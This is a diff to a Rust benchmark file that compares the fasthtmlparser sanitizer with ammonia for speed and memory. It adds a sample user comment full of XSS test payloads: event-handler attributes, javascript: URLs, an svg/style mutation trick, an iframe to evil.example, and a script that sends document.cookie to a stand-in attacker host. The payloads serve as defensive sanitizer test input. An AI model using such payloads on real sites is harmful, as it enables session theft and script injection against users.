@@ -1,17 +1,19 @@
 //! Benchmarks of fasthtmlparser against scraper (html5ever + selectors), tl and skyscraper (XPath) on the same pages
 //! as the .NET and Go benchmarks. Each library must extract the same records first. HTML → Markdown is compared with
-//! htmd and html2md: the time and the memory allocated per page.
+//! htmd and html2md, Sanitize with ammonia (its default builder): the time and the memory allocated per page.
 //!
 //!     cd bench && cargo run --release
 //!
-//! With `--check` it only checks the records; with `--markdown` it runs only the Markdown benchmark.
+//! With `--check` it only checks the records; with `--markdown` or `--sanitize` it runs only that benchmark.
 
 use std::alloc::{GlobalAlloc, Layout, System};
 use std::hint::black_box;
 use std::sync::atomic::{AtomicUsize, Ordering::Relaxed};
 use std::time::{Duration, Instant};
 
-use fasthtmlparser::{by, decode_html, CssQuery, Document, Tag, XPathQuery};
+use fasthtmlparser::{
+    by, decode_html, html_to_text, sanitize_html, CssQuery, Document, Tag, XPathQuery,
+};
 
 fn read(name: &str) -> String {
     std::fs::read_to_string(format!("{}/../testdata/{name}", env!("CARGO_MANIFEST_DIR"))).unwrap()
@@ -423,6 +425,46 @@ fn markdown_bench(pages: &[(&str, &String)]) {
     println!();
 }
 
+// ----- Sanitize -----
+
+/// A user comment of 1 KB with the usual tricks in it (the same as in the .NET SanitizeBenchmarks).
+const COMMENT: &str = concat!(
+    "<p>Great post! I <b>really</b> liked the part about <a href=\"https://example.com/foxes\" onclick=\"track()\">foxes</a>.</p>",
+    "<p style=\"color: red; background: url(javascript:alert(1))\">Here is my <i>own</i> list:</p>",
+    "<ul><li>first <img src=\"x\" onerror=\"alert(1)\"></li><li>second <a href=\"javascript:alert(2)\">click</a></li>",
+    "<li>third <script>document.location='https://evil.example/?c='+document.cookie</script></li></ul>",
+    "<blockquote>Quote from the article: <q>foxes are quick</q> &amp; dogs are lazy &lt;3</blockquote>",
+    "<svg><style><img src=x onerror=alert(3)></style></svg><iframe src=\"https://evil.example\"></iframe>",
+    "<p>Thanks, <span class=\"sig\" data-user=\"42\">Jane</span><br>PS: <code>&lt;b&gt;</code> is bold.</p>",
+    "<table><tr><th>Name</th><th>Score</th></tr><tr><td>Fox</td><td>10</td></tr></table><!-- end -->",
+);
+
+fn sanitize_ammonia(page: &str) -> String {
+    ammonia::clean(page)
+}
+
+fn sanitize_bench(pages: &[(&str, &str)]) {
+    println!("| Sanitize | library | time | throughput | allocated | peak |\n|---|---|---:|---:|---:|---:|");
+    for &(name, page) in pages {
+        // both have to keep the text of the page
+        let ours = html_to_text(&sanitize_html(page)).chars().count();
+        let theirs = html_to_text(&sanitize_ammonia(page)).chars().count();
+        assert!(
+            ours > 0 && theirs > 0 && ours >= theirs / 2 && theirs >= ours / 2,
+            "{name}: {ours} vs {theirs}"
+        );
+
+        let n = page.len();
+        markdown_row(name, "fasthtmlparser (parse + sanitize)", n, &mut || {
+            black_box(sanitize_html(black_box(page)));
+        });
+        markdown_row(name, "ammonia (default)", n, &mut || {
+            black_box(sanitize_ammonia(black_box(page)));
+        });
+    }
+    println!();
+}
+
 // ----- timing -----
 
 /// The median time per call of five batches.
@@ -498,6 +540,16 @@ fn main() {
     ] {
         assert!(markdown.contains("A Light in the ..."), "{markdown}");
     }
+    // both sanitizers keep the text of the page and drop the script of the comment
+    for safe in [sanitize_html(&books), sanitize_ammonia(&books)] {
+        assert!(html_to_text(&safe).contains("A Light in the ..."), "{safe}");
+    }
+    for safe in [sanitize_html(COMMENT), sanitize_ammonia(COMMENT)] {
+        assert!(
+            !safe.contains("script") && !safe.contains("onerror") && safe.contains("Jane"),
+            "{safe}"
+        );
+    }
     if std::env::args().any(|a| a == "--check") {
         return; // CI: the records only
     }
@@ -510,6 +562,17 @@ fn main() {
     ];
     if std::env::args().any(|a| a == "--markdown") {
         markdown_bench(&markdown_pages);
+        return;
+    }
+    let sanitize_pages = [
+        ("comment 1 KB", COMMENT),
+        ("quotes 11 KB", quotes.as_str()),
+        ("laptops 38 KB", laptops.as_str()),
+        ("books 51 KB", books.as_str()),
+        ("books x10 510 KB", books_x10.as_str()),
+    ];
+    if std::env::args().any(|a| a == "--sanitize") {
+        sanitize_bench(&sanitize_pages);
         return;
     }
 
@@ -566,4 +629,5 @@ fn main() {
     println!();
 
     markdown_bench(&markdown_pages);
+    sanitize_bench(&sanitize_pages);
 }
